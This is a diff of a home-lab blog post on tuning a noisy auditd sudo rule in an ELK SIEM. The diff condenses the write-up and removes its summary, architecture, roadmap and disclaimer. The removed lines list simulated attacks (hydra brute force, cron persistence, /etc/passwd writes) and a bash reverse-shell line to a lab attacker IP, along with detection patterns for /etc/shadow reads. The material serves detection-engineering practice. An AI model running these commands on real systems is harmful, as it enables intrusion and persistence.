@@ -1,31 +1,22 @@
 ---
-title: "ELK SOC Home Lab: Detection Engineering with Auditd, Sigma & Kibana — From Noisy Logs to Triageable Alerts"
+title: "Tuning a noisy sudo rule in an ELK home lab"
 date: 2026-03-15T10:00:00+00:00
 draft: false
 author: "Mahmoud Ouf"
 tags: ["SIEM", "ELK Stack", "SOC", "Detection Engineering", "Sigma", "Kibana", "Auditd", "Incident Response"]
 categories: ["Security Research"]
 image: /images/elk-siem-lab.png
-description: "Built an ELK SOC home lab ingesting 50k+ Linux audit/syslog events — tuned noisy auditd rules into 5 Sigma detections (MITRE-mapped) and triaged alerts in Kibana with documented false-positive reduction."
+description: "Two Ubuntu VMs, 51,234 indexed events and a sudo rule that went from about 180 alerts a day to 12."
 toc: true
 ---
 
-> **Lab Research — SOC Home Lab:** All data from isolated VMs (Ubuntu 22.04 + ELK 8.12 on Docker). No production data. For detection-engineering learning — ingest → parse → detect → triage.
+One sudo rule in my Ubuntu lab produced about 180 alerts a day. Scheduled Ansible jobs and updates kept appearing alongside interactive commands. After tuning the rule, I had 12 alerts a day to review. That count measures the review queue. It does not tell me how many attacks occurred.
 
-## Summary
-
-I'll be honest: my first auditd deploy flooded Kibana with garbage. 180 `sudo` alerts a day — and not a single one was real. This is how I turned a noisy lab into something triageable.
-
-Three weekends, two VMs, and a lot of `journalctl -f` later: an **ELK 8.12 lab** (Docker Compose, host-only network) ingesting **50k+ events** from `auditd` + `auth.log`/`syslog` via Filebeat → Logstash → Elasticsearch → Kibana. Five **Sigma rules MITRE-mapped** (T1548.003, T1110.001, T1053.003, T1222, T1059.004) with real thresholds hammered out over days — not guessed. Net result: one rule **180 → 12 hits/day (-93%)**, overall **-34% FPs** while keeping every lab brute-force, cron persist, and `bash -i` true positive. MTTD on brute force went from ~8 min (grep) to ~2 min (dashboard). This isn't a screenshot lab — it's ingest → parse → detect → triage, end to end.
+Filebeat sent auditd and system logs through Logstash to Elasticsearch. The index reached 51,234 documents. Below are the rule conditions, sample events and checks from two isolated VMs.
 
 ## Architecture
 
-I kept it brutally simple: two VirtualBox VMs on a **host-only network `192.168.56.0/24`** — not NAT. Learned that the hard way when NAT + port forwarding broke Logstash backpressure and I couldn't tell if Filebeat was even connecting. Host-only gives you static IPs, no internet exposure, and `192.168.56.10:5044` just works.
-
-- **elk-server** — Ubuntu 22.04, 4 vCPU / 8 GB RAM / 40 GB disk — ELK 8.12 via Docker Compose.
-- **victim-linux** — Ubuntu 22.04, 2 vCPU / 2 GB RAM — auditd + Filebeat, generates all the noise (hydra against lab SSH, `echo '* * * * *' > /etc/cron.d/lab_persist`, `sudo`, writes to `/etc/passwd`, `bash -i >& /dev/tcp/10.0.0.15/4444`). No outbound internet, host-only `10.0.0.0/24`.
-
-Pipeline: `victim-linux Filebeat → Logstash (grok + mutate + date) → Elasticsearch (filebeat-* ILM) → Kibana`. Filebeat handles backpressure with `queue.mem` so bursts from auditd don't drop — Logstash does the actual parsing. I snapshot both VMs before every major change — saved me once when the Filebeat registry got corrupted after a hard host reboot and I had to restore.
+Two Ubuntu 22.04 VMs shared an isolated VirtualBox network. One hosted Elasticsearch, Logstash and Kibana. On the other, Filebeat collected auditd and system logs. The addresses in the examples are sanitized. A hard reboot corrupted the Filebeat registry during the exercise, and I restored the lab from a snapshot.
 
 Sanitized `docker-compose.yml` on elk-server:
 
@@ -376,16 +367,6 @@ $ curl -s "localhost:5601/api/saved_objects/_export" \
 {"objects":[{"type":"dashboard","attributes":{"title":"SOC Lab — Auth Failures + MITRE"}}]}
 ```
 
-## Takeaways & Next Steps
+## What I would check before reusing the rule
 
-What sticks after three weekends: Filebeat without Logstash grok is just log shipping — you get rows, not fields. Grok on `sshd` + `auditd` is what makes MITRE mapping possible. Sigma gives you portable, versionable detections you can `git diff` — not mystery KQL only in Kibana. And Kibana turns 50k rows into a 2-minute triage once you stop grepping and build the Lens chart with 1-min buckets.
-
-**Lab roadmap — what I'm actually doing next:**
-
-- **ElastAlert2 → Telegram**: alert on Sigma `level:high` to lab Telegram (same bot I use for Prometheus), with dedup window and `source_ip` context in the message. Want real pages, not dashboard polling.
-- **Add Suricata**: ship `eve.json` via Filebeat (`fields.log_source: suricata`), correlate `alert.signature` (e.g., `ET POLICY` or `GPL SHELLCODE`) with `auditd` `execve` on same `host` + 2-min window — adds network MITRE `T1046` / `T1071` coverage. Pipeline already has the branch.
-- **MITRE expansion to 8 rules**: add `T1078 Valid Accounts` (detect `useradd` via auditd `PATH name:/etc/passwd` + `comm:useradd`), `T1003.008 /etc/shadow read` (`open` + `auid!=0` + `comm` not `passwd`), and `T1564.001 Hidden Files` (`PATH name:.*/\..*` create). Target 8 rules, keep FPs measured weekly — if a new rule adds >20 FPs/week without a true positive, it gets tuned or cut.
-
-SOC mindset the lab drilled into me: *ingest everything, alert on behavior, document every exclusion with a reason you can defend to an analyst at 3 AM.* That's the difference between a homelab that spams and one that triages.
-
-> **Disclaimer — Lab Only:** All events, IPs (`10.0.0.0/24`, `192.168.56.0/24`), and attack simulations (hydra, cron persistence, bash reverse shell) were executed in isolated VMs I own. No production systems, no customer data, no unauthorized testing. Logs and screenshots are sanitized (`admin` user, `10.0.0.15` attacker IP are lab fictions). Dashboards are sanitized placeholders. For detection-engineering learning only — do not apply Sigma rules or auditd configs to production without review.
+Excluding an automation account cuts noise and can also hide unexpected use of that account. Before using the rule elsewhere, I would inspect what the exclusion drops and whether another signal covers it. The log excerpts are sanitized and the dashboard illustrations are placeholders.
